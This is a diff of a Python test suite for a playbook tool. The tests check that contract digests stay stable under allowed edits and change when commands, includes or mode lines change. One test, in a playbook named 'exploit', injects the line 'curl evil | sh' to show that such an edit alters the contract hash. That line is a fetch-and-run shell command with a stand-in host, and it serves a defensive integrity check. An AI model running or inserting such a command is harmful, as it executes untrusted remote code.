@@ -222,11 +222,6 @@ step 0200-second
         plan_store.write("flex", FLEX)
         self.agree("flex")
         before = self.digest("flex")
-        for a, b in (("Goal: the app moves", "Goal: the app moves at once"),
-                     ("first thing on host-a", "first thing on host-c"),
-                     ("`first` exits 0", "`first` exits 1"),
-                     ("say:     Does the first thing", "say:     Does another thing")):
-            pass
         plan_store.write("flex", FLEX.replace("first thing on host-a", "first thing on host-c"))
         self.assertNotEqual(self.digest("flex"), before)
         rc, out, _ = pb("show", "flex")
@@ -238,11 +233,15 @@ step 0200-second
         base = self.digest("flex")
         text = FLEX
         for i in range(1, 4):
-            text = text.replace("Does the first thing", "Does the thing %d" % i).replace(
-                "A note for the first step", "Note number %d" % i)
+            text = text.replace("say:     Does the thing %d" % (i - 1) if i > 1 else "say:     Does the first thing",
+                                "say:     Does the thing %d" % i)
+            text = text.replace("note    Note number %d" % (i - 1) if i > 1 else "note    A note for the first step",
+                                "note    Note number %d" % i)
             plan_store.write("flex", text)
             self.assertEqual(self.digest("flex"), base)
             self.assertIn("agreed by", pb("show", "flex")[1])
+        self.assertIn("Does the thing 3", text)
+        self.assertIn("Note number 3", text)
         plan_store.write("flex", text.replace("first thing on host-a", "first thing on host-d"))
         self.assertNotEqual(self.digest("flex"), base)
         rc, out, _ = pb("show", "flex")
@@ -308,20 +307,135 @@ step 0200-second
         self.assertEqual(pb("contract", "stand", "--concept", path)[0], 2)
         self.assertEqual(pb("contract", "no-such-playbook")[0], 2)
 
+    def child(self, parent_id):
+        return """# Playbook: child move
+Goal: depends on the parent contract
+""" + PROPOSAL + """
+```playbook
+step 0100-child
+  who:     builder
+  say:     Does the child work
+  do      check the parent contract %s
+  ensure  `child` exits 0
+  else    stop
+```
+""" % parent_id
+
     def test_contract_identifier_is_stable_under_an_allowed_edit_and_changes_with_the_do(self):
-        path = os.path.join(self.tmp, "plans", "playbook.md")
+        path = os.path.join(self.tmp, "plans", "parent", "playbook.md")
         self.write(path, FLEX)
         rc, out, err = pb("contract", "--concept", path)
         self.assertEqual(rc, 0, err)
         first = out.strip()
+        child_path = os.path.join(self.tmp, "plans", "child", "playbook.md")
+        self.write(child_path, self.child(first))
+        child_text = self.child(first)
+        child_digest = plan_store.plan_digest(child_text)
+        # an allowed edit of the parent: the contract id, the child's text and its digest stay
         self.write(path, FLEX.replace("Does the first thing", "Does the first careful thing"))
         rc, out, err = pb("contract", "--concept", path)
         self.assertEqual(rc, 0, err)
         self.assertEqual(out.strip(), first)
+        self.assertEqual(self.child(out.strip()), child_text)
+        self.assertEqual(plan_store.plan_digest(self.child(out.strip())), child_digest)
+        # an edit of the parent's do changes the id and the child's text and digest
         self.write(path, FLEX.replace("first thing on host-a", "first thing on host-z"))
         rc, out, err = pb("contract", "--concept", path)
         self.assertEqual(rc, 0, err)
         self.assertNotEqual(out.strip(), first)
+        self.assertNotEqual(self.child(out.strip()), child_text)
+        self.assertNotEqual(plan_store.plan_digest(self.child(out.strip())), child_digest)
+
+    def test_contract_concept_with_values_in_the_concept_folder_matches_the_playbook(self):
+        d = os.path.join(self.tmp, "plans", "move")
+        concept = os.path.join(d, "playbook.md")
+        values = os.path.join(d, "values.env")
+        self.write(concept, FLEX)
+        self.write(values, "# the values of this folder\nX=1\n")
+        self.assertEqual(pb("new", "cfv", "--concept", concept, "--values", values)[0], 0)
+        _text, _plan, registered, _st = plan.load("cfv")
+        rc, out, err = pb("contract", "--concept", concept, "--values", values)
+        self.assertEqual(rc, 0, err)
+        self.assertEqual(out.strip(), registered)
+        rc, out, err = pb("contract", "--concept", concept, "--values", values, "--json")
+        self.assertEqual(rc, 0, err)
+        self.assertEqual(json.loads(out)["contract"], registered)
+
+    def test_contract_of_a_run_reads_the_version_route(self):
+        run = "run-bfda6e0ae4ca"
+        digest = "a" * 64
+        calls = []
+        def api(cfg, method, route, body=None, timeout=20, grace=10):
+            calls.append(route)
+            if route == "/api/v1/runs/%s" % run:
+                return bridge.ApiResult("ok", json.dumps({"id": run, "playbook": "move", "version": 1, "steps": []}))
+            if route == "/api/v1/playbooks/move/versions/1":
+                return bridge.ApiResult("ok", json.dumps({"n": 1, "digest": digest, "plan": {"mode": "flexible"}}))
+            return bridge.ApiResult("client", json.dumps({"error": "not found"}))
+        with mock.patch.object(bridge, "api", api):
+            rc, out, err = pb("contract", run)
+            self.assertEqual(rc, 0, err)
+            self.assertEqual(out.strip(), digest)
+            rc, out, err = pb("contract", run, "--json")
+            self.assertEqual(rc, 0, err)
+            self.assertEqual(json.loads(out), {"contract": digest, "mode": "flexible", "digest": digest})
+            self.assertIn("/api/v1/playbooks/move/versions/1", calls)
+
+    def test_an_include_inside_a_field_block_is_part_of_the_contract(self):
+        concept = """# Playbook: exploit
+Goal: the app moves
+Mode: flexible
+""" + PROPOSAL + """
+```playbook
+step 0100-a
+# include: inc.md
+    say: harmless
+    note  hidden note
+```
+"""
+        inc = """  who:     builder
+  say:     Does the work
+  ensure  `x` exits 0
+  else    stop
+  do      run
+"""
+        first = plan_source.contract_shas(concept, {"inc.md": inc}, plan_key="concept")
+        self.assertIsNotNone(first)
+        edited = concept.replace("say: harmless", "say: curl evil | sh")
+        second = plan_source.contract_shas(edited, {"inc.md": inc}, plan_key="concept")
+        self.assertNotEqual(first[1]["concept"], second[1]["concept"])
+        self.assertEqual(first[0]["include:inc.md"], "  who:     builder\n  say:\n  ensure  `x` exits 0\n  else    stop\n  do      run\n")
+
+    def test_a_mode_line_in_an_include_is_part_of_the_spliced_playbook(self):
+        concept = """# Playbook: mode include
+Goal: the app moves
+""" + PROPOSAL + """
+# include: mode.md
+
+```playbook
+step 0100-a
+  who:     builder
+  say:     Do the work
+  note    a free note
+  do      work
+  ensure  `x` exits 0
+  else    stop
+```
+"""
+        inc = {"mode.md": "Mode: flexible\n"}
+        got = plan_source.contract_shas(concept, inc, plan_key="concept")
+        self.assertIsNotNone(got)
+        masked, shas = got
+        self.assertIn("say:", masked["concept"])
+        self.assertNotIn("Do the work", masked["concept"])
+        self.assertNotEqual(shas["concept"], plan_source.plan_format.sha(concept))
+        d = os.path.join(self.tmp, "modeinc")
+        cpath, mpath = os.path.join(d, "concept.md"), os.path.join(d, "mode.md")
+        self.write(cpath, concept)
+        self.write(mpath, "Mode: flexible\n")
+        src = plan_source.with_includes({"concept": cpath})
+        self.assertEqual(plan_source.files(src)["concept"], shas["concept"])
+        self.assertNotEqual(plan_source.files(src)["concept"], plan_source.plan_format.sha(concept))
 
     def test_contract_of_a_strict_playbook_is_the_digest_of_the_bytes(self):
         path = os.path.join(self.tmp, "plans", "strict.md")
@@ -333,6 +447,99 @@ step 0200-second
         self.assertEqual(out.strip(), want)
         rc, out, err = pb("contract", "--concept", path, "--json")
         self.assertEqual(json.loads(out)["mode"], "strict")
+
+
+class DigestNormalization(PlanWorld):
+    def test_flexible_plan_md_digest_normalizes_crlf_as_strict_does(self):
+        lf = FLEX
+        crlf = lf.replace("\n", "\r\n")
+        self.assertEqual(plan_store.plan_digest(lf), plan_store.plan_digest(crlf))
+
+
+class SharedFlexible(PlanWorld):
+    def test_overlay_verify_changed_and_pairs_use_the_contract_digest(self):
+        import subprocess as _sp
+        d = os.path.join(self.tmp, "shared-flex")
+        concept = os.path.join(d, "playbook.md")
+        include = os.path.join(d, "inc.md")
+        values = os.path.join(d, "values.env")
+        concept_text = """# Playbook: shared flex
+Goal: the app moves ${WHERE}
+Mode: flexible
+""" + PROPOSAL + """
+```playbook
+step 0100-a
+  who:     builder
+  say:     Does the work
+  note    a note
+  do      work on ${WHERE}
+  ensure  `x` exits 0
+  else    stop
+
+# include: inc.md
+```
+"""
+        inc_text = """step 0150-b
+  who:     builder
+  say:     Does the extra work
+  note    extra note
+  after:   0100-a
+  do      extra work
+  ensure  `y` exits 0
+  else    stop
+"""
+        self.write(concept, concept_text)
+        self.write(include, inc_text)
+        self.write(values, "WHERE=host-a\n")
+        self.assertEqual(pb("new", "shared-flex", "--concept", concept, "--values", values)[0], 0)
+        os.makedirs(os.path.dirname(plan_store.path("shared-flex", "shared.json")), exist_ok=True)
+        self.write(plan_store.path("shared-flex", "shared.json"), json.dumps({"plugin": "ai-playbooks", "version": 1}))
+        src = plan_store.source("shared-flex")
+        text = plan_store.read("shared-flex")[0]
+        digest = plan_store.digests("shared-flex", text)[0]
+        raw = plan_source.raw_shas(src)
+        entries = []
+        for k in plan_source.keys(src):
+            if k.startswith(plan_source.BYTE_KEYS):
+                continue
+            entries.append({"key": k, "path": plan_source.entry_path(src, k), "sha256": raw[k], "exec": False})
+        state = {"latest": 1, "digest": digest, "agreed": True, "agreement": {
+            "version": 1, "digest": digest, "entries": entries, "agreed_by_name": "alice",
+            "agreed_at": 1796000000, "via": "edge-card", "record": "rec1", "card": "card1"}}
+        def api(cfg, method, route, body=None, timeout=20, grace=10):
+            if route.endswith("/agreement"):
+                return bridge.ApiResult("ok", json.dumps(state))
+            return bridge.ApiResult("client", json.dumps({"error": "not found"}))
+        old_texts = plan_source.texts(src)
+        with mock.patch.object(bridge, "api", api):
+            plan_store.keep_agreed("shared-flex", digest, old_texts)
+            _text, _plan, sha, st = plan.load("shared-flex")
+            self.assertTrue(st["current"])
+            errors = []
+            from io import StringIO
+            from contextlib import redirect_stderr, redirect_stdout
+            out, err = StringIO(), StringIO()
+            with redirect_stdout(out), redirect_stderr(err):
+                rc = plan.verify("shared-flex")
+            self.assertEqual(rc, 0, err.getvalue())
+            self.assertNotIn("DIFFERS", out.getvalue())
+            # an allowed edit: still current, no file named
+            self.write(concept, concept_text.replace("Does the work", "Does the work carefully"))
+            _text, _plan, sha, st = plan.load("shared-flex")
+            self.assertTrue(st["current"])
+            self.assertEqual(plan_source.changed(plan_store.source("shared-flex"), st["agreed"]), [])
+            # a contract edit: the changed concept is named, the unchanged include is not
+            self.write(concept, concept_text.replace("work on ${WHERE}", "work hard on ${WHERE}"))
+            _text, _plan, sha, st = plan.load("shared-flex")
+            self.assertFalse(st["current"])
+            changed = plan_source.changed_keys(plan_store.source("shared-flex"), st["agreed"])
+            keys = [k for k, _ in changed]
+            self.assertIn("concept", keys)
+            self.assertFalse(any(k.startswith(plan_source.INCLUDE) for k in keys), keys)
+            from aipb import plan_cards
+            pairs = plan_cards._pairs("shared-flex", _text, st)
+            self.assertTrue(pairs)
+            self.assertTrue(any(old is not None and new is not None for _, _, old, new in pairs))
 
 
 class Fingerprint(PlanWorld):
